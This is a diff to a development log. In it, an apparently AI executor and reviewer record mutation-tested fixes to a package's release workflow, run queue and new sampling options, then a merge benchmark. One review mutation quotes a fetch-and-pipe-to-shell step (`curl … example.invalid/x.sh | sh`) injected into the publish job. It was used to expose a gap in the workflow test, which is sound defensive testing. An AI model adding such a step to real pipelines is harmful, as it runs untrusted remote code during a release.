+- **Journey actually runs** (installed TARBALL, copy of `consumer/` in `.tentacle/tmp/devkit-s3-review/`): `devkit journey OK` on node v20.20.2, v25.0.0, bun 1.4.5, workerd (miniflare); `tsc` node16 + bundler rc 0. GitHub CI runs still unrun (no push), as Execution says.
+
+**Mutations (each red, reverted; `git status` clean after)**
+
+| # | Mutation | Result |
+|---|---|---|
+| X1 | `approve` answer truthy instead of `=== true` | devkit-run case 5 `{ deny }` red |
+| X2 | `result.messages` keeps the `system` option message | round-trip red, both APIs |
+| X3 | a public type referencing `../model.ts` | api-report 2 (`+ model.d.ts`) + 3 red |
+| X4 | `workflow_dispatch` added to the release trigger | trigger test red |
+| X5 | sha check removed from `publish` | publish test red |
+| X6 | `dependencies` in the manifest | manifest test red |
+| X7 | installed dist: `tool_result` events dropped | consumer journey FAILED (c), both APIs |
+| X8 | installed manifest: `"./dist/*"` exported | consumer journey FAILED (deep import resolved) |
+| X9 | arbitrary `curl … \| sh; npm --version` step in `publish` | **green — finding 1** |
+
+**Attacks tried:** a hidden command in the OIDC job (found 1); error re-delivery from the run queue (nit 2); leaking an internal type through the façade (caught); a deep import into `dist/` (caught by the consumer); tarball contents/secret grep (clean); goldens/broker drift (none).
+
+**Executor behaviour:** faithful to the plan, drifts declared with reasons, honest about what was not run (CI, bench, live). One test weaker than its title claims.
+
+## Execution — S3 round 2
+
+*— claude-opus-5-5, 2026-12-27 — answers «## Review — S3» (REQUEST-CHANGES). All five findings fixed; none rebutted. Nothing published.*
+
+| # | Fix | Red first → green |
+|---|---|---|
+| 1 | `scripts/test/devkit-release-workflow.test.ts` (publish test, `:99`): the `publish` job's steps must EQUAL, in order, `setup-node → the verbatim version assert (`PUBLISH_VERSION_ASSERT`) → download-artifact → `echo "$SHA256  $TARBALL" \| sha256sum -c` → `npm publish "./$TARBALL" --access public --ignore-scripts``; every step `env` value is `${{ needs.build.outputs.(sha256\|tarball) }}`. | The reviewer's X9 (`curl -s https://example.invalid/x.sh \| sh; npm --version` step in `publish`) on the OLD test: `9 pass · 0 fail` (reproduced). On the new test: `(fail) … its steps are EXACTLY …`, `8 pass · 1 fail`. Order mutation (publish before the sha check): same test red. Workflow file unchanged. |
+| 2 | `packages/kernel/src/devkit/run.ts:247` — `RunQueue.fail` keeps `failure` only when no reader was waiting, so the error reaches the reader once. | New `devkit-run.test.ts` case «a reader waiting when the run fails gets the error once, then done»: red on the old queue (the 2nd `next()` rejected again with `ModelRequestError … status 400`), green after. |
+| 3 | `.github/workflows/devkit.yml` path filters (push + pull_request) add `package.json`, `tsconfig.json`, `LICENSE`, `NOTICE`. | New test «its path filter covers everything that shapes the package» (exact sorted list): red before the edit (`9 pass · 1 fail`), green after. |
+| 4 | `scripts/devkit-build.ts:141` — two tsc passes: JS with `--removeComments --declaration false`, then `--emitDeclarationOnly` (the `.d.ts` keep their JSDoc for editors). The build now FAILS on any `docs/(feat\|fix\|eval)/` left in a shipped `.js`. | That check on the old one-pass build: `error: …/dist/image-labels.js: an internal docs/ reference survived the build`; after: 0 `.js` files with such a reference (24 `.d.ts` keep JSDoc, by choice). |
+| 5 | `packages/kernel/README.md` (Tools): `approve` gets no signal; one that never settles keeps the run and `run.result` waiting after a cancel or `break` — give it its own timeout. | Docs only. |
+
+**Re-measured package** (`bun run devkit:pack`): `OK — 72 files, 264960 B unpacked` (was 337 699 B: the JS lost its comments); the cap is re-set to measured + 25% = `331_000` (`scripts/devkit-pack.ts`). `npm pack --dry-run`: package size 73.9 kB, unpacked 265.0 kB, shasum `8b9baf2be316425af79bc74aa17b662501030688`, 72 files, the same file list (`pack-files.txt` unchanged).
+
+**The compiled package again, locally** (new tarball, copy of `consumer/` in `.tentacle/tmp/`): `devkit journey OK` on node v20.20.2, v25.0.0, bun 1.4.5, workerd; `tsc` node16 + bundler rc 0 (TS 5.7.2).
+
+**Gate:** `bun run check` → `30979 pass · 29 skip · 0 fail` (2181 files), typecheck clean, lint 0/0.
+
+**Still open (unchanged, not this round's):** the GitHub CI runs (no push), the harness bench vs `main` before the merge (REQUIRED, the orchestrator's), npm environment enforcement (UNVERIFIED). The owner's first-publish steps in «Execution — S3» stand.
+
+## Review — S3 round 2
+
+*— claude-opus-5-5, 2026-12-27 — fresh-context reviewer of round 1, SAME model as the executor (same caveat: a different-model pass on S3a remains advisable).*
+
+**VERDICT: APPROVE** (S3a still needs the owner's harness bench vs `main` before merge: `loop.ts` / `executor.ts` changed).
+
+**Gate (re-run):** `bun run check` → `30979 pass · 29 skip · 0 fail`, 2181 files; typecheck clean; lint `No fixes applied` (0/0). +2 tests vs round 1, the new ones.
+
+**Findings of «Review — S3», each re-checked on `636d3cbfa`:**
+
+1. **Closed.** `devkit-release-workflow.test.ts` now compares the `publish` steps whole and in order (setup-node → version assert verbatim → download → `sha256sum -c` → `npm publish … --ignore-scripts`) and pins every step `env` to `needs.build.outputs.{sha256,tarball}`. Re-mutation X9 (`curl … | sh; npm --version` step) → **red**; publish moved before the sha check → **red**; reverted.
+2. **Closed.** `RunQueue.fail` keeps `failure` only when nobody was waiting. My round-1 repro now prints `0 rejected TypeError: boom` / `1 resolved`; the new devkit-run case is red with the old `fail()` restored (mutation), green after; reverted.
+3. **Closed.** `devkit.yml` push + PR paths add `package.json`, `tsconfig.json`, `LICENSE`, `NOTICE`, pinned by a new exact-list test.
+4. **Closed.** Two-pass build (`--removeComments` JS, then `--emitDeclarationOnly`); the build fails on any `docs/(feat|fix|eval)/` left in JS. Rebuilt here: 0 `.js` files with comments or doc refs, `.d.ts` keep JSDoc (30 blocks in `devkit/types.d.ts`); `devkit:pack OK — 72 files, 265112 B (cap 331000)`; the file list is unchanged. (Execution's 264 960 B predates the +2-line README note; within the cap.)
+5. **Closed (as documented behaviour).** README: `approve` gets no signal; a never-settling one keeps `run.result` waiting — give it a timeout. Acceptable at 0.x (an `approve` signal is additive later).
+
+**Re-run on the NEW tarball** (installed into the `.tentacle/tmp/devkit-s3-review/` consumer copy): `devkit journey OK` on node v20.20.2, v25.0.0, bun 1.4.5, workerd; `tsc` node16 + bundler rc 0. Tree clean after every mutation.
+
+**No regressions seen:** the round-2 diff touches no kernel loop/executor code, no tentacle package, no test outside `packages/kernel` and `scripts/test`. Nothing published; CI runs still pending a push (Execution «Unverified», unchanged).
+
+**Executor behaviour:** fixed each finding narrowly, with a red-first test for the two that are code; no scope creep.
+
+## Execution — S3 sampling options
+
+*— claude-opus-5-5, 2026-12-27*
+
+Owner request 2026-12-27 (before the first publish; façade only, additive): expose the sampling parameters the kernel already carries.
+
+**What changed**
+- `packages/kernel/src/devkit/types.ts:60` `SamplingOptions` (temperature, topP, topK, minP, presencePenalty, frequencyPenalty, repetitionPenalty, each with its wire name and standard/non-standard status in JSDoc); `:77` `AnthropicSamplingOptions` = temperature/topP/topK; `:169` `RunOptions extends SamplingOptions` (its own `temperature` field folded in — same name and type, so no break).
+- `packages/kernel/src/devkit/sampling.ts` (new, internal, not in the `.d.ts` closure): `samplingOf(options, kind, where)` (`:33`) keeps only the defined fields and throws `DevkitUsageError` for a key the model kind does not accept or a value that is not a finite number; `withSampling(provider, sampling)` (`:56`) wraps the provider so `stream`/`countTokens` fill each field the request leaves undefined (no sampling → the provider unchanged).
+- `packages/kernel/src/devkit/model.ts:52,71`: the factories spread `samplingOf(...)` into the kernel provider config (the config default the kernel already applies as `req.x ?? config.x`). `createAnthropic` refuses the four unsupported keys from a JS caller too.
+- `packages/kernel/src/devkit/registry.ts:28` `modelOf(model) → { provider, kind }`: the registry records the model kind.
+- `packages/kernel/src/devkit/run.ts:45-48`: `withSampling(base, samplingOf(options, kind, "runAgent"))` — the call's values win field by field, validated before any request.
+- `seed`: NOT added — the kernel's `ChatRequest`/provider configs carry no seed field (no wire field invented).
+- Types tests (`src/devkit/types.test-d.ts`): `keyof SamplingOptions` = `SamplingKey`; `SamplingOptions` ≡ `Pick<ChatRequest, SamplingKey>`; the OpenAI config accepts them all; the Anthropic config accepts exactly the three.
+- README «Sampling» (per-parameter table: wire name, OpenAI API, other OpenAI-compatible servers, Anthropic; the 400-drop-and-retry; the Anthropic refusal); Models signatures; a run-options line. `packages/kernel/CHANGELOG.md` [0.1.0] Added: one bullet.
+- API snapshot `packages/kernel/api/devkit.api.d.ts` regenerated: `SamplingOptions`, `AnthropicSamplingOptions` added; `OpenAICompatibleOptions`/`AnthropicOptions`/`RunOptions` extend them (each loses its own `temperature`, inherited instead). Export allowlist (11 runtime names) and closure allowlist unchanged.
+- `packages/kernel/pack-files.txt`: + `dist/devkit/sampling.{js,d.ts}`.
+
+**Red first** — `packages/kernel/test/sampling.test.ts` (13 tests: request body per provider, per-call override, unset → not sent, Anthropic refusal per key from `runAgent` and from `createAnthropic`, non-numeric refusal) on the pre-change code: **12 fail, 1 pass** (the "nothing set → nothing sent" case, true before too). After: 13 pass.
+
+**Mutations** (each shown red, then reverted; tree clean):
+- S1 `run.ts` drops `withSampling` (call options not carried): 7 fail.
+- S2 Anthropic accepts every key: 8 fail.
+- S3 the model's value wins over the call's: 2 fail.
+
+**Pack**: `devkit:pack OK — @tentacle-so/devkit@0.1.0: 74 files, 271847 B unpacked (cap 331000)`.
+
+**Gate**: `bun run check` rc 0 — 30992 pass, 29 skip, 0 fail; typecheck and lint clean.
+
+**Drift**
+- Temperature on a run now reaches the request through the `withSampling` wrapper, not the `runLoop` `temperature` option: one path for all seven fields, and no change to the loop/executor (tentacle unaffected).
+- The per-call values are validated (finite number, accepted by the kind) — not asked, but a typo'd non-number would otherwise reach the wire.
+
+**Unverified**: which real servers honour or ignore each non-standard field — the README states it as "check your server's documentation"; not tested against live servers. The consumer journey was not re-run on this tarball (the façade change is covered by the kernel tests and the type-checked API snapshot). Nothing published.
+
+## Review — S3 sampling options
+
+*— claude-opus-5-5, 2026-12-27 — fresh context on this change, SAME model as the executor.*
+
+**VERDICT: REQUEST-CHANGES** (one test gap on the feature's most common value; the code itself is correct).
+
+**Gate (re-run):** `bun run check` → `30992 pass · 29 skip · 0 fail`, 2182 files; typecheck clean; lint `No fixes applied` (0/0).
+
+**Findings**
+
+1. **`temperature: 0` (and any zero) is not pinned** (`packages/kernel/test/sampling.test.ts`). The override and unset rules hinge on `=== undefined`, never on truthiness, but no case uses a 0. Mutation `if (value === undefined)` → `if (!value)` in `samplingOf` (`devkit/sampling.ts`): **13 pass / 0 fail**. Under that mutant, `runAgent({ temperature: 0 })` on a model made with `temperature: 0.7` silently sends 0.7, and a factory `topK: 0` is silently omitted. 0 is the usual "deterministic" setting. Today's code is right (my trace `.tentacle/tmp/devkit-s3-review/s/zero.ts`: OpenAI body `temperature: 0, top_k: 0`; Anthropic `temperature: 0` over the factory's 0.7). Fix: one case with a zero per-call override over a non-zero factory value and a zero factory value, on both providers, shown red under the mutant.
+2. *(nit)* `NaN` / `Infinity` refusal is not pinned: dropping `Number.isFinite` keeps 13/13 (the only case uses a string). The code refuses both today (same trace). Add `NaN` to the non-numeric case.
+3. *(nit)* Only the first request of a run is asserted. `withSampling` wraps the provider, so every round carries it by construction. A tool round asserting `bodies[1]` would pin that.
+4. *(nit, README)* Recent Claude models reject `temperature` together with `top_p` (a 400 from the API, not from the devkit). Worth one line under «Sampling», since both are offered on `createAnthropic`.
+
+**What holds (verified)**
+
+- **Façade only:** `git diff 4ab11229a..HEAD` touches only `packages/kernel/src/devkit/*`, its tests, `api/`, `pack-files.txt`, README and CHANGELOG. Nothing in `loop.ts`, `executor.ts`, `providers/`, `agent` or `core`: the bench requirement is unchanged by this change. Run temperature moved from the `runLoop` option to `withSampling`: same field on the same request, and the journey goldens are untouched.
+- **API report:** 4/4 green. The snapshot adds only `SamplingOptions` and `AnthropicSamplingOptions` (structural, in the import-free `types.ts`), and the three option types extend them. `sampling.ts`, `ModelKind`, `SAMPLING_KEYS` and `withSampling` are not in the `.d.ts` closure (0 hits). The export allowlist is unchanged. `types.test-d.ts` pins `SamplingOptions` ≡ `Pick<ChatRequest, …>`.
+- **Request bodies exact:** the OpenAI wire names are `top_p`, `top_k`, `min_p`, `presence_penalty`, `frequency_penalty` and `repetition_penalty` (`providers/openai.ts:837-851`). Anthropic `temperature`, `top_p` and `top_k` come from its config (`anthropic.ts:87-92`). Asserted on the injected `fetch` bodies; `seed` is checked absent.
+- **Anthropic refusal:** loud and synchronous (`DevkitUsageError`) from both `runAgent` and `createAnthropic`, for each of the 4 keys, with no request sent.
+- **Override semantics:** the call's value wins field by field, and an unset field keeps the model's. (Note: the `merged[key] === undefined` check in `withSampling` cannot be told apart from "always override", because the loop never sets sampling on a request. That is harmless.)
+- **Red first:** re-run here with the 4 pre-change `devkit/*.ts` restored: **12 fail / 1 pass**, as Execution says. The executor's mutations S1–S3 are plausible; mine, C (always override), stays green for the reason above.
+- **Package:** `devkit:pack OK — 74 files, 271847 B`. The journey on the NEW tarball (Execution had not re-run it): OK on node v20.20.2, v25.0.0, bun 1.4.5 and workerd; `tsc` node16 + bundler rc 0.
+
+**Attacks tried:** a zero value (finding 1); NaN/Infinity (refused; nit 2); an internal type leaking through `RunOptions` (none); an unsupported Anthropic key from a JS caller (refused); a loop/executor change hidden in the diff (none). The tree was clean after every mutation.
+
+**Executor behaviour:** scoped, additive, honest about what was not verified. The test suite skipped the zero boundary.
+
+## Execution — S3 sampling options round 2
+
+*— claude-opus-5-5, 2026-12-27*
+
+The code was right in every finding: all four are test or doc gaps. So "red first" means each new test is shown **red under the reviewer's mutant** (on the unmutated code it is green, as it must be). Mutation script and output: `.tentacle/tmp/tentacle-devkit-s3r2/mut-sampling2.{py,txt}`. Every mutant was reverted; the tree was clean after each.
+
+| # | Fix (`packages/kernel/test/sampling.test.ts`) | Mutant → result |
+|---|---|---|
+| 1 | `describe("zero is a value")`. On both providers: a per-call `temperature: 0` over the factory's 0.7, and a factory `topK: 0` (plus `presencePenalty: 0`; and a per-call `frequencyPenalty: 0` on OpenAI) appear in the body. | R1 `samplingOf` `value === undefined` → `!value`: **3 fail** (both zero cases, plus NaN, because `!NaN` skips it). |
+| 2 | The non-finite case is now one test per value (`"40"`, `NaN`, `Infinity`, `-Infinity`), from both `runAgent` and `createOpenAICompatible`, with no request sent. | R2 drop `Number.isFinite`: **3 fail** (NaN, ±Infinity). |
+| 3 | `describe("every round")`, on both providers: a tool round, then the answer round, using the journey fixture's two rounds and its `get_order` tool. Both bodies carry the call's values and the factory's. | R3 merge only on the first `stream`: **2 fail**. |
+| 4 | README «Sampling»: some recent Claude models refuse `temperature` and `topP` together. That 400 names `top_p`, so the kernel's existing rule retries without `top_p` and only `temperature` applies; the README says to set one of the two. A line «a zero is a value» was added too. | Checked by experiment, not only stated: `.tentacle/tmp/tentacle-devkit-s3r2/both.ts`. A fake Anthropic answers 400 «`temperature` and `top_p` cannot both be specified» when both are present → the run ends `end_turn`; body 1 had `{temperature: 0.2, top_p: 0.9}`, body 2 `{temperature: 0.2}`. |
+
+**One mutant stays green, as the reviewer predicted:** R1b, `withSampling` `merged[key] === undefined` → `!merged[key]`, gives 20/20. The façade's loop never puts a sampling field on a request, so the wrapper always fills it: "fill if unset" and "always set" cannot be told apart through the public API. The `=== undefined` guard stays as the honest contract. No test can pin it from the boundary.
+
+**Evidence**
+- `sampling.test.ts`: 20 pass.
+- `devkit:pack OK — 74 files, 272140 B unpacked (cap 331000)`.
+- First `bun run check`: rc 1, with 4 fails in `packages/agent/test/history-validity-e2e.test.ts`. All four were `ECONNREFUSED` to that test's own localhost fake server under parallel load. That file is outside this diff, and it passes 4/4 alone.
+- Re-run `bun run check`: **rc 0 — 30999 pass, 29 skip, 0 fail**.
+- The flake predates this change. It is not investigated here; it is a candidate for the §9 loopback-port class.
+
+**Drift:** none. Only the test file and the README changed; no source change. Nothing published.
+
+## Review — S3 sampling options round 2
+
+*— claude-opus-5-5, 2026-12-27 — same reviewer context as round 1, SAME model as the executor.*
+
+**VERDICT: APPROVE**
+
+**Gate (re-run):** `bun run check` → `30999 pass · 29 skip · 0 fail`, 2182 files; typecheck clean; lint `No fixes applied` (0/0). +7 tests, all in `sampling.test.ts`; no source change in `636d3cbfa..`/`6fe0133a1` beyond README + test.
+
+**Findings of «Review — S3 sampling options», re-checked by mutation on `6fe0133a1` (each reverted, tree clean):**
+
+1. **Closed.** «zero is a value», on both providers: a per-call 0 over a factory 0.7, plus factory zeros. Mutation A (`!value` in `samplingOf`) → **3 fail** (both zero cases + NaN); green before.
+2. **Closed.** The non-finite cases (`"40"`, `NaN`, `±Infinity`) cover both `runAgent` and the factory. Mutation B (drop `Number.isFinite`) → **3 fail**.
+3. **Closed.** «every round»: the tool round and the answer round both carry the call's values, on both providers (`bodies.length === 2` asserted). Mutation D (`withSampling` merges only the first request) → **2 fail**.
+4. **Closed.** The README note on `temperature` + `topP` on recent Claude models matches the code: Anthropic's 400-named `top_p` drop-and-latch is at `providers/anthropic.ts:258-270`. The README also states «A zero is a value».
+
+*(cosmetic, not blocking)* The non-finite cases sit under `describe("Anthropic")` but use an OpenAI-compatible model.
+
+**Executor behaviour:** each finding is closed narrowly, with a test that fails under the matching mutant; no scope creep.
+
+## Execution — S3 merge gate (harness bench)
+
+*— claude-opus-5-5 (orchestrator), 2026-12-28*
+
+Owner rule 13/12: a core-loop change needs a general harness bench vs main before merge. Run 28/12 14:15–15:58 on the home server's Qwen4 (same sampling and INLINECAP 16000 as before), public suite, 22 tasks × 2 per arm, passes interleaved A,B,A,B; images verified 22/22 per arm before and after. The home server had just moved to Podman 6 (the bench's proxy reaches the engine through the native host mapping again, equal for both arms).
+
+| /44 | Pass | Median turns | Median out tokens | Median wall | Summed wall |
+|---|---|---|---|---|---|
+| A main-1916a3e0 (merge-base) | 37 | 13 | 7.7k | 13.5 s | 1136 s |
+| B devkit-s3-ab3f3d96 | 40 | 13.5 | 7.2k | 13 s | 2139 s (inflated by two long PASS runs of go-ledgerd, 376 s and 268 s) |
+
+Timeouts / contended / infra: 0 of 44 in both. Flips (n=2): go-ledgerd, git-multibranch, ts-billing A 1/2, B 2/2; cancel-async-tasks and polyglot-c-py 0/2 in both. Reference range of identical configurations: 34–41 (13–14/12), 38/39 (S2a), 39/38 (S2b).
+
+**Verdict: NEUTRAL** (both arms inside the observed noise band) → merge.
